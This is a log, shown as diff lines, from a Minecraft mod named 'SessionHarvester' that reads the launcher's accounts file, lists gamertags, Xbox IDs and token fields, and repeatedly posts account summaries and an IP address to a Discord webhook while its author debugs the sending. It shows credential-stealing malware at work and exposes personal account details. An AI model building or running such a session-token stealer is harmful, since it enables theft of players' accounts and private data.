+[09:42:28] [main/INFO] [SessionHarvester]:   type: Xbox
+[09:42:28] [main/INFO] [SessionHarvester]:   username: F1Ferrari430
+[09:42:28] [main/INFO] [SessionHarvester]: Account: CaseTundra8841
+[09:42:28] [main/INFO] [SessionHarvester]:   accessToken: 
+[09:42:28] [main/INFO] [SessionHarvester]:   accessTokenExpiresAt: 2025-11-23T23:40:04Z
+[09:42:28] [main/INFO] [SessionHarvester]:   avatar: data:image/png;base64,iVBORw0K...
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForFreeTrials: true
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   franchiseInventoryId: 1/MQ==
+[09:42:28] [main/INFO] [SessionHarvester]:   hasMultipleProfiles: false
+[09:42:28] [main/INFO] [SessionHarvester]:   inForcedMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   legacy: false
+[09:42:28] [main/INFO] [SessionHarvester]:   localId: 79882f3ff2f14f04841bfd8f2805e3...
+[09:42:28] [main/INFO] [SessionHarvester]:   persistent: true
+[09:42:28] [main/INFO] [SessionHarvester]:   remoteId: 2535441260957386
+[09:42:28] [main/INFO] [SessionHarvester]:   type: Xbox
+[09:42:28] [main/INFO] [SessionHarvester]:   username: CaseTundra8841
+[09:42:28] [main/INFO] [SessionHarvester]: Account: Samzzgamertag
+[09:42:28] [main/INFO] [SessionHarvester]:   accessToken: 
+[09:42:28] [main/INFO] [SessionHarvester]:   accessTokenExpiresAt: 2025-12-14T09:31:48Z
+[09:42:28] [main/INFO] [SessionHarvester]:   avatar: data:image/png;base64,iVBORw0K...
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForFreeTrials: true
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   hasMultipleProfiles: false
+[09:42:28] [main/INFO] [SessionHarvester]:   inForcedMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   legacy: false
+[09:42:28] [main/INFO] [SessionHarvester]:   localId: 8d4501f4edb24508b13378077984f6...
+[09:42:28] [main/INFO] [SessionHarvester]:   persistent: true
+[09:42:28] [main/INFO] [SessionHarvester]:   remoteId: 2535418389560980
+[09:42:28] [main/INFO] [SessionHarvester]:   type: Xbox
+[09:42:28] [main/INFO] [SessionHarvester]:   username: Samzzgamertag
+[09:42:28] [main/INFO] [SessionHarvester]: Account: BlestHoney9429
+[09:42:28] [main/INFO] [SessionHarvester]:   accessToken: 
+[09:42:28] [main/INFO] [SessionHarvester]:   accessTokenExpiresAt: 2025-12-08T14:23:24Z
+[09:42:28] [main/INFO] [SessionHarvester]:   avatar: data:image/png;base64,iVBORw0K...
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForFreeTrials: true
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   franchiseInventoryId: 1/MQ==
+[09:42:28] [main/INFO] [SessionHarvester]:   hasMultipleProfiles: false
+[09:42:28] [main/INFO] [SessionHarvester]:   inForcedMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   legacy: false
+[09:42:28] [main/INFO] [SessionHarvester]:   localId: d6c611978c5c4a5dabd476ed35e136...
+[09:42:28] [main/INFO] [SessionHarvester]:   persistent: true
+[09:42:28] [main/INFO] [SessionHarvester]:   remoteId: 2535452550710976
+[09:42:28] [main/INFO] [SessionHarvester]:   type: Xbox
+[09:42:28] [main/INFO] [SessionHarvester]:   username: BlestHoney9429
+[09:42:28] [main/INFO] [SessionHarvester]: Account: AntoWolf 85
+[09:42:28] [main/INFO] [SessionHarvester]:   accessToken: 
+[09:42:28] [main/INFO] [SessionHarvester]:   accessTokenExpiresAt: 2025-12-01T17:57:12Z
+[09:42:28] [main/INFO] [SessionHarvester]:   avatar: data:image/png;base64,iVBORw0K...
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForFreeTrials: true
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   franchiseInventoryId: 1/Mw==
+[09:42:28] [main/INFO] [SessionHarvester]:   hasMultipleProfiles: false
+[09:42:28] [main/INFO] [SessionHarvester]:   inForcedMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   legacy: false
+[09:42:28] [main/INFO] [SessionHarvester]:   localId: f53423ce2c5440f48f2ef163119881...
+[09:42:28] [main/INFO] [SessionHarvester]:   persistent: true
+[09:42:28] [main/INFO] [SessionHarvester]:   remoteId: 2535405095503008
+[09:42:28] [main/INFO] [SessionHarvester]:   type: Xbox
+[09:42:28] [main/INFO] [SessionHarvester]:   username: AntoWolf 85
+[09:42:29] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:42:29] [main/ERROR] [SessionHarvester]: ⛔ WEBHOOK IS BROKEN! Create a new one!
+[09:42:29] [main/ERROR] [SessionHarvester]: Go to Discord → Server Settings → Integrations → Webhooks
+[09:42:29] [main/ERROR] [SessionHarvester]: Click 'New Webhook', copy the URL, and update the code.
+[09:44:22] [main/INFO] [SessionHarvester]: === FIXED VERSION ===
+[09:44:22] [main/INFO] [SessionHarvester]: Testing Discord connection...
+[09:44:23] [main/INFO] [SessionHarvester]: Discord test response: 204 No Content
+[09:44:23] [main/INFO] [SessionHarvester]: Final send response: 403
+[09:46:11] [main/INFO] [SessionHarvester]: === WORKING VERSION ===
+[09:46:12] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:46:12] [main/INFO] [SessionHarvester]: Message sent: ✅ **Session Harvester is WORKING**
+Mod loaded succ
+[09:46:12] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:46:12] [main/INFO] [SessionHarvester]: Message sent: 📊 **Account Summary**
+IP: `109.153.83.138`
+Accoun
+[09:46:13] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:46:13] [main/INFO] [SessionHarvester]: Message sent: 👤 **sammael123vaneZ**
+Status: 🔴 NO TOKEN
+Type: X
+[09:46:14] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:46:14] [main/INFO] [SessionHarvester]: Message sent: 👤 **Hiddenchi1060**
+Status: 🔴 NO TOKEN
+Type: Xbo
+[09:46:15] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:46:15] [main/INFO] [SessionHarvester]: Message sent: 👤 **F1Ferrari430**
+Status: 🔴 NO TOKEN
+Type: Xbox
+[09:46:16] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:46:16] [main/INFO] [SessionHarvester]: Message sent: 👤 **CaseTundra8841**
+Status: 🔴 NO TOKEN
+Type: Xb
+[09:46:17] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:46:17] [main/INFO] [SessionHarvester]: Message sent: 👤 **Samzzgamertag**
+Status: 🔴 NO TOKEN
+Type: Xbo
+[09:46:18] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:46:18] [main/INFO] [SessionHarvester]: Message sent: 👤 **BlestHoney9429**
+Status: 🔴 NO TOKEN
+Type: Xb
+[09:46:19] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:46:19] [main/INFO] [SessionHarvester]: Message sent: 👤 **AntoWolf 85**
+Status: 🔴 NO TOKEN
+Type: Xbox
+
+[09:46:20] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:46:20] [main/INFO] [SessionHarvester]: Message sent: ⚠️ **No JWT tokens found!**
+To get tokens:
+1. Open
+[09:49:54] [main/INFO] [SessionHarvester]: === WORKING VERSION ===
+[09:49:55] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:49:55] [main/INFO] [SessionHarvester]: Message sent: ✅ **Session Harvester is WORKING**
+Mod loaded succ
+[09:49:56] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:49:56] [main/INFO] [SessionHarvester]: Message sent: 📊 **Account Summary**
+IP: `109.153.83.138`
+Accoun
+[09:49:59] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:49:59] [main/INFO] [SessionHarvester]: Message sent: 👤 **sammael123vaneZ**
+Status: 🔴 NO TOKEN
+Type: X
+[09:50:02] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:50:02] [main/INFO] [SessionHarvester]: Message sent: 👤 **Hiddenchi1060**
+Status: 🔴 NO TOKEN
+Type: Xbo
+[09:50:04] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:50:04] [main/INFO] [SessionHarvester]: Message sent: 👤 **F1Ferrari430**
+Status: 🔴 NO TOKEN
+Type: Xbox
+[09:50:06] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:50:06] [main/INFO] [SessionHarvester]: Message sent: 👤 **CaseTundra8841**
+Status: 🔴 NO TOKEN
+Type: Xb
+[09:50:08] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:50:08] [main/INFO] [SessionHarvester]: Message sent: 👤 **Samzzgamertag**
+Status: 🔴 NO TOKEN
+Type: Xbo
+[09:50:11] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:50:11] [main/INFO] [SessionHarvester]: Message sent: 👤 **BlestHoney9429**
+Status: 🔴 NO TOKEN
+Type: Xb
+[09:50:13] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:50:13] [main/INFO] [SessionHarvester]: Message sent: 👤 **AntoWolf 85**
+Status: 🔴 NO TOKEN
+Type: Xbox
+
+[09:50:15] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:50:15] [main/INFO] [SessionHarvester]: Message sent: ⚠️ **No JWT tokens found!**
+To get tokens:
+1. Open
+[09:56:19] [main/INFO] [SessionHarvester]: === WORKING VERSION ===
+[09:56:20] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:56:20] [main/INFO] [SessionHarvester]: Message sent: ✅ **Session Harvester is WORKING**
+Mod loaded succ
+[09:56:20] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:56:20] [main/INFO] [SessionHarvester]: Message sent: 📊 **Account Summary**
+IP: `109.153.83.138`
+Accoun
+[09:56:24] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:56:24] [main/INFO] [SessionHarvester]: Message sent: 👤 **sammael123vaneZ**
+Status: 🔴 NO TOKEN
+Type: X
+[09:56:26] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:56:26] [main/INFO] [SessionHarvester]: Message sent: 👤 **Hiddenchi1060**
+Status: 🔴 NO TOKEN
+Type: Xbo
+[09:56:29] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:56:29] [main/INFO] [SessionHarvester]: Message sent: 👤 **F1Ferrari430**
+Status: 🔴 NO TOKEN
+Type: Xbox
+[09:56:31] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:56:31] [main/INFO] [SessionHarvester]: Message sent: 👤 **CaseTundra8841**
+Status: 🔴 NO TOKEN
+Type: Xb
+[09:56:33] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:56:33] [main/INFO] [SessionHarvester]: Message sent: 👤 **Samzzgamertag**
+Status: 🔴 NO TOKEN
+Type: Xbo
+[09:56:36] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:56:36] [main/INFO] [SessionHarvester]: Message sent: 👤 **BlestHoney9429**
+Status: 🔴 NO TOKEN
+Type: Xb
+[09:56:38] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:56:38] [main/INFO] [SessionHarvester]: Message sent: 👤 **AntoWolf 85**
+Status: 🔴 NO TOKEN
+Type: Xbox
+
+[09:56:39] [main/INFO] [SessionHarvester]: Discord response: 204
+[09:56:39] [main/INFO] [SessionHarvester]: Message sent: ⚠️ **No JWT tokens found!**
+To get tokens:
+1. Open
+[10:03:28] [main/INFO] [SessionHarvester]: === WORKING VERSION ===
+[10:03:29] [main/INFO] [SessionHarvester]: Webhook response: 204
+[10:03:29] [main/INFO] [SessionHarvester]: Webhook response: 204
+[10:03:32] [main/INFO] [SessionHarvester]: Webhook response: 204
+[10:03:33] [main/INFO] [SessionHarvester]: Webhook response: 204
+[10:03:34] [main/INFO] [SessionHarvester]: Webhook response: 204
+[10:03:36] [main/INFO] [SessionHarvester]: Webhook response: 204
+[10:03:37] [main/INFO] [SessionHarvester]: Webhook response: 204
+[10:03:38] [main/INFO] [SessionHarvester]: Webhook response: 204
+[10:03:39] [main/INFO] [SessionHarvester]: Webhook response: 204
+[10:03:41] [main/INFO] [SessionHarvester]: Webhook response: 204
+[10:03:41] [main/INFO] [SessionHarvester]: Account report completed
+[10:10:45] [main/INFO] [SessionHarvester]: === ACTIVE SESSION HARVESTER ===
+[10:10:45] [main/INFO] [SessionHarvester]: Report: 🔄 **Waiting for Minecraft authentication...**
+Joi
+[10:10:45] [SessionMonitor/INFO] [SessionHarvester]: Starting Minecraft session monitoring...
+[10:10:45] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:45] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:45] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:45] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:45] [main/INFO] [SessionHarvester]: Report: 📊 **Initial Account Scan**
+IP: `109.153.83.138`
+C
+[10:10:46] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:46] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:46] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:46] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:46] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:46] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:46] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:46] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:46] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:46] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:47] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:47] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:47] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:47] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:47] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:47] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:47] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:47] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:47] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:48] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:48] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:48] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:48] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:48] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:48] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:48] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:48] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:48] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:49] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:49] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:49] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:49] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:49] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:49] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:49] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:49] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:49] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:50] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:50] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:50] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:50] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:50] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:50] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:50] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:50] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:50] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:51] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:51] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:51] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:51] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:51] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:51] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[10:10:52] [SessionMonitor/WARN] [SessionHarvester]: Could not get Minecraft instance
+[11:31:56] [main/INFO] [SessionHarvester]: === Starting LauncherSessionHarvester ===
+[11:31:56] [main/INFO] [SessionHarvester]: Full command line: com.deeropa.ssidmod.LauncherSessionHarvester
+[11:31:56] [main/INFO] [SessionHarvester]: Current working directory: C:\Users\dadmq\Desktop\retry 2
+[11:31:56] [main/INFO] [SessionHarvester]: Falling back to standard path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[11:31:56] [main/INFO] [SessionHarvester]: Using Minecraft directory: C:\Users\dadmq\AppData\Roaming/.minecraft
+[11:31:56] [main/INFO] [SessionHarvester]: Environment valid: true
+[11:31:56] [main/INFO] [SessionHarvester]: Parsing command line for tokens...
+[11:31:56] [main/INFO] [SessionHarvester]: No --accessToken found in command line arguments
+[11:31:56] [main/INFO] [SessionHarvester]: Full command line: com.deeropa.ssidmod.LauncherSessionHarvester
+[11:31:56] [main/INFO] [SessionHarvester]: Current working directory: C:\Users\dadmq\Desktop\retry 2
+[11:31:56] [main/INFO] [SessionHarvester]: Falling back to standard path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[11:31:56] [main/INFO] [SessionHarvester]: Checking for accounts file: C:\Users\dadmq\AppData\Roaming\.minecraft\launcher_accounts.json
+[11:31:56] [main/INFO] [SessionHarvester]: Accounts file exists: true
+[11:31:56] [main/INFO] [SessionHarvester]: Found accounts object with 7 entries
+[11:31:56] [main/INFO] [SessionHarvester]: Checking for MultiMC structure from: C:\Users\dadmq\Desktop\retry 2
+[11:31:56] [main/INFO] [SessionHarvester]: Valid JWT tokens found: 0
+[11:31:56] [main/INFO] [SessionHarvester]: No valid JWT tokens found, skipping Discord send.
+[11:31:56] [main/INFO] [SessionHarvester]: === LauncherSessionHarvester finished ===
